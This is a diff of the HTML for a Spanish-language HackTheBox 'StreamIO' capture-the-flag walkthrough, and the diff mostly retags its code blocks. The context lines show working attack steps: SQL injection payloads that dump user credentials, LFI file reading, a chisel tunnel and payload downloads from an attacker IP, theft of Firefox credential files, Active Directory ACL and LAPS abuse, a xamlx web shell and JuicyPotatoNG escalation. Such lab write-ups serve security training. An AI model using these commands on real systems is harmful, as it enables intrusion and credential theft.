@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -239,31 +238,31 @@ ID           Response   Lines    Word       Chars       Payload
 <a href="/hackthebox/streamio/4.png" target="_blank"><div><p><img src="/hackthebox/streamio/4.png"></p></div></a>
 
 <p class="plain-text">Despues de probar varias cosas en la web encontramos una <code class="language-plaintext highlighter-rouge">inyección sql</code> donde podemos ver reflejadas las columnas <code class="language-plaintext highlighter-rouge">2</code> y <code class="language-plaintext highlighter-rouge">3</code> en este caso usaremos la <code class="language-plaintext highlighter-rouge">2</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="sql"><div class="highlight"><pre class="highlight">
 <code><span class="s">test' </span><span class="o">union select </span><span class="mi">1</span><span class="p">,</span><span class="mi">2</span><span class="p">,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6</span><span class="p">;</span><span class="c1">-- -  </span>
 </code></pre></div></div><br>
 <a href="/hackthebox/streamio/5.png" target="_blank"><div><p><img src="/hackthebox/streamio/5.png"></p></div></a>
 
 <p class="plain-text">Seleccionamos el campo <code class="language-plaintext highlighter-rouge">name</code> de <code class="language-plaintext highlighter-rouge">sysdatabases</code>, al hacer esto nos devolvera todas las <code class="language-plaintext highlighter-rouge">bases de datos</code> existentes en el servidor, nos quedaremos con <code class="language-plaintext highlighter-rouge">streamio</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="sql"><div class="highlight"><pre class="highlight">
 <code><span class="s">test' </span><span class="o">union select </span><span class="mi">1</span><span class="p">,name,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6 </span><span class="o">from </span><span class="p">sysdatabases;</span><span class="c1">-- -  </span>
 </code></pre></div></div><br>
 <a href="/hackthebox/streamio/6.png" target="_blank"><div><p><img src="/hackthebox/streamio/6.png"></p></div></a>
 
 <p class="plain-text">Ya que tenemos el nombre de la base de datos podemos enumerar sus <code class="language-plaintext highlighter-rouge">tablas</code>, en este caso solo encontramos 2 <code class="language-plaintext highlighter-rouge">movies</code> y la que parece mas prometedora <code class="language-plaintext highlighter-rouge">users</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="sql"><div class="highlight"><pre class="highlight">
 <code><span class="s">test' </span><span class="o">union select </span><span class="mi">1</span><span class="p">,name,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6 </span><span class="o">from </span><span class="mi">streamio</span><span class="p">.</span><span class="mi">sys</span><span class="p">.tables;</span><span class="c1">-- -  </span>
 </code></pre></div></div><br>
 <a href="/hackthebox/streamio/7.png" target="_blank"><div><p><img src="/hackthebox/streamio/7.png"></p></div></a>
 
 <p class="plain-text">Sabemos que existe una tabla <code class="language-plaintext highlighter-rouge">users</code>, podemos enumerar las <code class="language-plaintext highlighter-rouge">columnas</code> de ella donde lo que parece ser interesante es simplemente <code class="language-plaintext highlighter-rouge">username</code> y <code class="language-plaintext highlighter-rouge">password</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="sql"><div class="highlight"><pre class="highlight">
 <code><span class="s">test' </span><span class="o">union select </span><span class="mi">1</span><span class="p">,name,</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6 </span><span class="o">from </span><span class="mi">streamio</span><span class="p">.</span><span class="mi">sys</span><span class="p">.columns </span><span class="o">where </span><span class="p">object_id </span><span class="o">= </span><span class="p">object_id(</span><span class="s">'users'</span><span class="p">);</span><span class="c1">-- -  </span>
 </code></pre></div></div><br>
 <a href="/hackthebox/streamio/8.png" target="_blank"><div><p><img src="/hackthebox/streamio/8.png"></p></div></a>
 
 <p class="plain-text">Finalmente podemos dumpear ambas columnas utilizando la funcion <code class="language-plaintext highlighter-rouge">concat</code> para sus valores reflejados juntos en la misma columna que en este caso es la <code class="language-plaintext highlighter-rouge">2</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="sql"><div class="highlight"><pre class="highlight">
 <code><span class="s">test' </span><span class="o">union select </span><span class="mi">1</span><span class="p">,concat(username,password),</span><span class="mi">3</span><span class="p">,</span><span class="mi">4</span><span class="p">,</span><span class="mi">5</span><span class="p">,</span><span class="mi">6 </span><span class="o">from </span><span class="mi">streamio</span><span class="p">.</span><span class="mi">dbo</span><span class="p">.users;</span><span class="c1">-- -  </span>
 </code></pre></div></div><br>
 <a href="/hackthebox/streamio/12.png" target="_blank"><div><p><img src="/hackthebox/streamio/12.png"></p></div></a>
@@ -412,7 +411,7 @@ ID           Response   Lines    Word       Chars       Payload
 </code></pre></div></div><br>
 
 <p class="plain-text">Al cargar su contenido, en las ultimas lineas nos encontramos con un php que espera un parametro <code class="language-plaintext highlighter-rouge">include</code> por POST al cual hace un <code class="language-plaintext highlighter-rouge">eval</code> a su <code class="language-plaintext highlighter-rouge">file_get_contents</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="php"><div class="highlight"><pre class="highlight">
 <code><span class="ve">❯ curl</span><span class="p"> -sk</span><span class="am"> "https://streamio.htb/admin/?debug=php://filter/convert.base64-encode/resource=master.php"</span><span class="p"> -b </span><span class="am">"PHPSESSID=0sejb2rtbukpsp3e8lfj2biq49"</span><span class="p"> | </span><span class="ve">grep</span><span class="p"> -oP </span><span class="am">'(?<=only)[^\t]*'</span><span class="p"> | </span><span class="ve">base64</span><span class="p"> -d | </span><span class="ve">tail</span><span class="p"> -n9  
 &lt?php
 </span><span class="o">if</span><span class="p">(</span><span class="o">isset</span><span class="p">($_POST[</span><span class="s">'include'</span><span class="p">]))
@@ -475,7 +474,7 @@ PS C:\inetpub\streamio.htb\admin></span>
 <br><h3 class="post-title">Shell - nikk37</h3><br>
 
 <p class="plain-text">En el <code class="language-plaintext highlighter-rouge">index.php</code> habiamos encontrado credenciales para la <code class="language-plaintext highlighter-rouge">db</code> asi que con <code class="language-plaintext highlighter-rouge">chisel</code> creamos un tunel y nos enviamos el puerto <code class="language-plaintext highlighter-rouge">1433</code> de la maquina a nuestro host local</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\chisel.exe </span><span class="p">client 10.10.14.10:9999 R:1433:127.0.0.1:1433  
 PS C:\ProgramData></span>
 </code></pre></div></div><br>
@@ -592,7 +591,7 @@ PS C:\Users\nikk37\Documents></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Para enumerar el <code class="language-plaintext highlighter-rouge">windows</code> podemos usar <a href="https://github.com/carlospolop/PEASS-ng/tree/master/winPEAS">Winpeas</a>, el cual iniciamos subiendo simplemente utilizando la funcion <code class="language-plaintext highlighter-rouge">upload</code> la cual esta incluida en <code class="language-plaintext highlighter-rouge">evil-winrm</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\nikk37\Documents> </span><span class="am">upload </span><span class="p">winpeas.exe
 </span><span class="az">
 Info: Uploading winpeas.exe to C:\Users\nikk37\Documents\winpeas.exe  
@@ -612,7 +611,7 @@ PS C:\Users\nikk37\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Necesitamos solo 2 archivos para poder dumpear todas las <code class="language-plaintext highlighter-rouge">credenciales</code> de Firefox en texto plano, y estos son el archivo <code class="language-plaintext highlighter-rouge">key4.db</code> y el archivo <code class="language-plaintext highlighter-rouge">logins.json</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\nikk37\Documents> </span><span class="am">download </span><span class="p">C:\Users\nikk37\AppData\Roaming\Mozilla\Firefox\Profiles\br53rxeg.default-release\key4.db
 </span><span class="az">
 Info: Downloading C:\Users\nikk37\AppData\Roaming\Mozilla\Firefox\Profiles\br53rxeg.default-release\key4.db to key4.db
@@ -751,7 +750,7 @@ INFO: Compressing output into 20230504074848_bloodhound.zip</span>
 <a href="/hackthebox/streamio/13.png" target="_blank"><div><p><img src="/hackthebox/streamio/13.png"></p></div></a>
 
 <p class="plain-text">Iniciaremos subiendo el script <a href="https://github.com/PowerShellMafia/PowerSploit/blob/master/Recon/PowerView.ps1">PowerView.ps1</a> e importandolo ya que nos ayudara con algunas funciones que usaremos para explotar los privilegios que vimos antes</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\nikk37\Documents> </span><span class="am">upload </span><span class="p">PowerView.ps1
 </span><span class="az">
 Info: Uploading PowerView.ps1 to C:\Users\nikk37\Documents\PowerView.ps1  
@@ -765,21 +764,21 @@ PS C:\Users\nikk37\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ya que los privilegios parten desde el usuario <code class="language-plaintext highlighter-rouge">JDgodd</code> definimos su credencial</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\nikk37\Documents> </span><span class="ve">$SecPassword </span><span class="c1">= </span><span class="am">ConvertTo-SecureString </span><span class="az">'JDg0dd1s@d0p3cr3@t0r' </span><span class="c1">-AsPlainText -Force</span><span class="p">
 PS C:\Users\nikk37\Documents> </span><span class="ve">$Cred </span><span class="c1">= </span><span class="am">New-Object </span><span class="p">System.Management.Automation.PSCredential(</span><span class="az">'streamio.htb\JDgodd'</span><span class="p">, </span><span class="ve">$SecPassword</span><span class="p">)  
 PS C:\Users\nikk37\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Tenemos el privilegio <code class="language-plaintext highlighter-rouge">WriteOwner</code> sobre el grupo <code class="language-plaintext highlighter-rouge">Core Staff</code> sin embargo no somos parte de el, asi que agregamos al usuario <code class="language-plaintext highlighter-rouge">JDgodd</code> al grupo Core Staff</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\nikk37\Documents> </span><span class="am">Add-DomainObjectAcl </span><span class="c1">-TargetIdentity </span><span class="az">'Core Staff' </span><span class="c1">-PrincipalIdentity </span><span class="az">'streamio\JDgodd' </span><span class="c1">-Credential </span><span class="ve">$Cred</span><span class="p">  
 PS C:\Users\nikk37\Documents> </span><span class="am">Add-DomainGroupMember </span><span class="c1">-Identity </span><span class="az">'Core Staff' </span><span class="c1">-Members </span><span class="az">'streamio\JDgodd' </span><span class="c1">-Credential </span><span class="ve">$Cred</span><span class="p">
 PS C:\Users\nikk37\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Comprobamos los grupos del usuario <code class="language-plaintext highlighter-rouge">JDgodd</code> y ahora podemos ver <code class="language-plaintext highlighter-rouge">Core Staff</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\nikk37\Documents> </span><span class="am">Get-ADPrincipalGroupMembership </span><span class="p">JDgodd | </span><span class="am">Select </span><span class="p">Name  
 
 Name
@@ -791,7 +790,7 @@ PS C:\Users\nikk37\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Para obtener la contraseña de <code class="language-plaintext highlighter-rouge">laps</code> podemos hacerlo desde powershell usando <code class="language-plaintext highlighter-rouge">Get-ADComputer</code> solicitando el valor de la propiedad <code class="language-plaintext highlighter-rouge">ms-mcs-admpwd</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\nikk37\Documents> </span><span class="am">Get-ADComputer </span><span class="p">DC</span><span class="c1"> -Property </span><span class="az">'ms-mcs-admpwd' </span><span class="c1">-Credential </span><span class="ve">$Cred</span><span class="p">  
 
 DistinguishedName : CN=DC,OU=Domain Controllers,DC=streamIO,DC=htb
@@ -845,7 +844,7 @@ PS C:\Users\Administrator\Documents></span>
 <br><h3 class="post-title">Extra - Administrator</h3><br>
 
 <p class="plain-text">Volviendo a la shell de <code class="language-plaintext highlighter-rouge">yoshihide</code> podemos ver que en la ruta por defecto del <code class="language-plaintext highlighter-rouge">IIS</code> el usuario tiene privilegios Full o <code class="language-plaintext highlighter-rouge">F</code> sobre el directorio por lo que podemos escribir</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\inetpub\wwwroot> </span><span class="am">whoami</span><span class="p">
 streamio\yoshihide
 PS C:\inetpub\wwwroot> </span><span class="am">icacls</span><span class="p"> .
@@ -875,7 +874,7 @@ PS C:\inetpub\wwwroot></span>
 <a href="/hackthebox/streamio/16.png" target="_blank"><div><p><img src="/hackthebox/streamio/16.png"></p></div></a>
 
 <p class="plain-text">Buscando posibles formas de ejecutar comandos en el IIS llegamos a una <a href="https://research.nccgroup.com/2019/08/23/getting-shell-with-xamlx-files/">investigación</a> que nos muestra una posible forma de ejecutar comandos con archivos <code class="language-plaintext highlighter-rouge">xamlx</code>, solo necesitaremos los 2 archivos que nos dan, el <code class="language-plaintext highlighter-rouge">web.config</code> con la configuración y un archivo <code class="language-plaintext highlighter-rouge">xamlx</code> que nos ejecute como comando el <code class="language-plaintext highlighter-rouge">shell.exe</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="xml"><div class="highlight"><pre class="highlight">
 <code><span class="p">&lt?xml version="1.0" encoding="UTF-8"?>
 &ltconfiguration>
   &ltsystem.webServer>
@@ -888,7 +887,7 @@ PS C:\inetpub\wwwroot></span>
 &lt/configuration></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="xml"><div class="highlight"><pre class="highlight">
 <code><span class="p">&ltWorkflowService ConfigurationName="Service1" Name="Service1" xmlns="http://schemas.microsoft.com/netfx/2009/xaml/servicemodel" xmlns:p="http://schemas.microsoft.com/netfx/2009/xaml/activities" xmlns:x="http://schemas.microsoft.com/winfx/2006/xaml" xmlns:p1="http://schemas.microsoft.com/netfx/2009/xaml/activities" >  
   &ltp:Sequence DisplayName="Sequential Service">
     &ltTransactedReceiveScope Request="{x:Reference __r0}">
@@ -908,7 +907,7 @@ PS C:\inetpub\wwwroot></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Ya con estos archivos los subimos al equipo en el directorio <code class="language-plaintext highlighter-rouge">C:\inetpub\wwwroot</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\inetpub\wwwroot> </span><span class="am">curl </span><span class="p">10.10.14.10/web.config </span><span class="c1">-o </span><span class="p">web.config  
 PS C:\inetpub\wwwroot> </span><span class="am">curl </span><span class="p">10.10.14.10/shell.xamlx </span><span class="c1">-o </span><span class="p">shell.xamlx  
 PS C:\inetpub\wwwroot></span>
@@ -946,7 +945,7 @@ PS C:\windows\system32\inetsrv></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Con este privilegio podemos usar <a href="https://github.com/antonioCoco/JuicyPotatoNG">JuicyPotatoNG</a> para asi poder suplantar al usuario <code class="language-plaintext highlighter-rouge">nt authority\system</code> y ejecutar nuevamente el shell.exe que enviara una shell</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\ProgramData> </span><span class="am">.\JuicyPotatoNG.exe </span><span class="c1">-t</span><span class="p"> * </span><span class="c1">-p </span><span class="p">shell.exe
 
 	 JuicyPotatoNG
